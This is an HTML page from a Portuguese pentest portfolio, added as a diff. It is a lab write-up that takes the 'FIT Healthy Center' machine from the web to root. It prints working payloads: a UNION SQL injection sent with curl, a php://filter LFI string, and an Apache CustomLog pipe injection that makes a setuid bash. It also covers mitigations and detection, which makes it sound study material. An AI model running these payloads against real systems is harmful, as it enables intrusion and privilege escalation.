@@ -1,0 +1,113 @@
+<!doctype html>
+<html lang="pt-BR">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'self'; style-src 'self'; font-src 'self'; img-src 'self' data:; connect-src 'none'; base-uri 'none'; form-action 'none'; object-src 'none'; upgrade-insecure-requests">
+<meta name="referrer" content="no-referrer">
+<meta name="description" content="Kaidra — portfólio de segurança ofensiva.">
+<title>FIT Healthy Center — Kaidra</title>
+<link rel="stylesheet" href="../assets/app.css">
+<script src="../assets/theme.js"></script>
+</head>
+<body>
+<input type="checkbox" id="nt" class="nav-toggle">
+<label for="nt" class="nav-burger"><span class="mk">☰</span> Menu</label>
+<div class="layout">
+<aside class="sidebar">
+<a class="sb-brand" href="../index.html"><span class="mark">K</span>Kaidra<span class="tag">X</span></a>
+<div class="sb-sub">Segurança ofensiva</div>
+<button type="button" id="themeToggle" class="theme-toggle" aria-label="Alternar tema"><span class="tt-ico tt-to-light">☀</span><span class="tt-ico tt-to-dark">☾</span><span class="tt-lbl tt-to-light">Tema claro</span><span class="tt-lbl tt-to-dark">Tema escuro</span></button>
+<nav class="sb-nav">
+<a href="../index.html">LEIA-ME</a>
+<div class="sb-group">Certificações e notas</div>
+<a href="../certificacoes/roteiro.html">Roteiro: virar pentester / red team</a>
+<div class="sb-group">Relatórios</div>
+<a href="../writeups/htb-unclaimed.html">HTB — Unclaimed</a>
+<a href="../writeups/htb-eureka.html">HTB — Eureka</a>
+<a href="../writeups/vulnhub-napping.html">VulnHub — Napping</a>
+<a href="../writeups/vikings.html">VulnHub — Vikings</a>
+<a href="../writeups/vulnhub-lupinone.html">VulnHub — LupinOne</a>
+<div class="sb-group">Máquinas / Labs</div>
+<a href="../writeups/fit-healthy.html" class="active">FIT Healthy</a>
+<a href="../writeups/cartao-seguro.html">Cartão Seguro</a>
+<a href="../writeups/windows-privesc.html">Windows: Scheduled Task</a>
+<div class="sb-group">Artigos / Blog</div>
+<a href="../artigos/index.html">Todos os posts</a>
+<a href="../artigos/linux-privesc.html">Arsenal de Linux PrivEsc</a>
+<div class="sb-group">Projetos</div>
+<a href="../home-lab/index.html">Home Lab</a>
+</nav>
+<div class="sb-foot">Material de estudo · labs autorizados · <a href="../index.html#contato">contato</a></div>
+</aside>
+<main class="content">
+<section class="writeup" id="fit-healthy"><div class="wrap">
+  <a class="back" href="../index.html#labs">← voltar ao portfólio</a>
+  <h1>FIT Healthy Center — da web ao root</h1>
+  <div class="meta-row">
+    <span class="plat">ExploitMind · Lab D002</span>
+    <span class="diff critico">CRÍTICO</span>
+    <span class="tag">SQLi UNION</span><span class="tag">auth bypass</span><span class="tag">LFI php://filter</span>
+    <span class="tag">reuso de senha</span><span class="tag">sudo privesc</span>
+  </div>
+
+  <div class="wu-sec">
+    <h2>resumo</h2>
+    <p class="u-muted">Aplicação de gestão de academia (dois vhosts). O comprometimento parte de OSINT no código-fonte público, passa por SQL Injection não autenticada que devolve credenciais em texto plano, LFI para leitura de código-fonte e termina em root via abuso de uma regra <code>sudo</code> combinada com um arquivo de configuração gravável.</p>
+  </div>
+
+  <div class="wu-sec">
+    <h2>a cadeia</h2>
+    <ol class="steps">
+      <li><span class="num">1</span><div class="body"><span class="st">Recon — vhost e fingerprint (OSINT)</span>
+        <p>Painel <code>gestao.fithealthy.expm</code> descoberto por fuzzing do header <code>Host</code>. A app é um deploy não customizado de um projeto open-source do GitHub — o <code>gym.sql</code> público entrega o schema inteiro do banco antes do primeiro payload (CWE-200).</p></div></li>
+      <li><span class="num">2</span><div class="body"><span class="st">Acesso inicial — SQLi UNION sem autenticação</span>
+        <p>O endpoint <code>gym_search.php</code> responde a POST direto, sem sessão (CWE-862), e concatena o parâmetro na query. Um <code>UNION SELECT</code> de 4 colunas puxa usuário e senha da tabela <code>login</code> para os campos renderizados:</p>
+        <pre><code>curl -s -H "Host: gestao.fithealthy.expm" \
+  "http://10.0.0.11/gym_search.php" \
+  --data-urlencode "name=x' UNION SELECT id,uname,pwd,4 FROM login#"
+
+# → admin : <span class="masked">[senha em texto plano — mascarada]</span></code></pre>
+        <p>Senha em texto plano no banco (CWE-256): a própria aplicação entrega a credencial de admin em uma requisição.</p></div></li>
+      <li><span class="num">3</span><div class="body"><span class="st">LFI — leitura de código-fonte via php://filter</span>
+        <p>O parâmetro <code>info</code> do roteador cai num <code>include(@$info)</code> sem sanitização. O wrapper devolve o PHP em Base64 em vez de executá-lo, expondo <code>db.php</code>:</p>
+        <pre><code>home.php?info=php://filter/convert.base64-encode/resource=db.php</code></pre></div></li>
+      <li><span class="num">4</span><div class="body"><span class="st">Pivot — reuso de credencial para SSH</span>
+        <p>A senha hard-coded do banco em <code>db.php</code> (CWE-798) foi reusada como senha de sistema do usuário <code>george</code> → shell via SSH.</p></div></li>
+      <li><span class="num">5</span><div class="body"><span class="st">Privesc — sudo + config do Apache gravável → root</span>
+        <p><code>george</code> pode <code>sudo systemctl restart apache2</code> (NOPASSWD) <em>e</em> consegue escrever no <code>.conf</code> do Apache. Injeta uma diretiva <code>CustomLog "|comando"</code> que o processo master executa como root no restart:</p>
+        <pre><code>echo 'CustomLog "|/bin/sh -c '\''cp /bin/bash /tmp/rb;chmod 4755 /tmp/rb'\''" combined' \
+  >> /etc/apache2/sites-available/fithealthy.conf
+sudo systemctl restart apache2
+/tmp/rb -p        # euid=0 (root)</code></pre></div></li>
+    </ol>
+  </div>
+
+  <div class="wu-sec">
+    <h2>mecanismo — por que funciona</h2>
+    <div class="mech">
+      <p><b>SQLi UNION:</b> o PHP só imprime o que o MySQL devolve; ele não sabe de qual tabela veio a linha. Como a query original tem 4 colunas, um <code>UNION SELECT</code> com 4 valores da tabela <code>login</code> cai exatamente nos campos renderizados.</p>
+      <p><b>LFI com php://filter:</b> <code>include()</code> executaria o <code>.php</code> (nada de código-fonte). O filtro <code>convert.base64-encode</code> transforma o arquivo num blob Base64 inofensivo, que o <code>include</code> só ecoa — contornando a execução e vazando o fonte.</p>
+      <p><b>Privesc:</b> o master do Apache é iniciado pelo systemd como root e relê toda a config <em>ainda como root</em>, antes do drop de privilégio para os workers <code>www-data</code>. A diretiva de log com pipe roda via <code>popen()</code> nesse momento — logo, como root. A regra sudo isolada é inofensiva; é a combinação com o arquivo gravável (CWE-732) que vira root.</p>
+    </div>
+  </div>
+
+  <div class="wu-sec">
+    <h2>detecção / mitigação</h2>
+    <div class="fix"><ul>
+      <li><b>Prepared statements</b> (mysqli/PDO) matam a classe inteira de UNION SQLi.</li>
+      <li><b>Hash forte</b> (bcrypt/argon2) — sozinho já neutraliza o vazamento de credencial mesmo com a SQLi presente.</li>
+      <li>Remover o <code>else { include(@$info) }</code>: whitelist fechada, sem fallback.</li>
+      <li>Nunca reusar a senha do banco como senha de SO; config crítica <b>não</b> gravável por usuário não-root.</li>
+      <li><b>Detecção:</b> alterações no <code>.conf</code> do Apache fora de janela de deploy, ou um <code>CustomLog</code> com <code>|</code>, são sinais claros (FIM / auditd em <code>/etc/apache2</code>).</li>
+    </ul></div>
+  </div>
+</div></section>
+<footer><div class="wrap">
+  <span class="foot-note">// construído para estudo de pentest · labs próprios e autorizados</span>
+  <div class="links"><a href="../index.html">topo ↑</a><span class="foot-note">DCPT → CRTA → eJPT → CRTP → CPTS → OSCP</span></div>
+</div></footer>
+</main>
+</div>
+</body>
+</html>
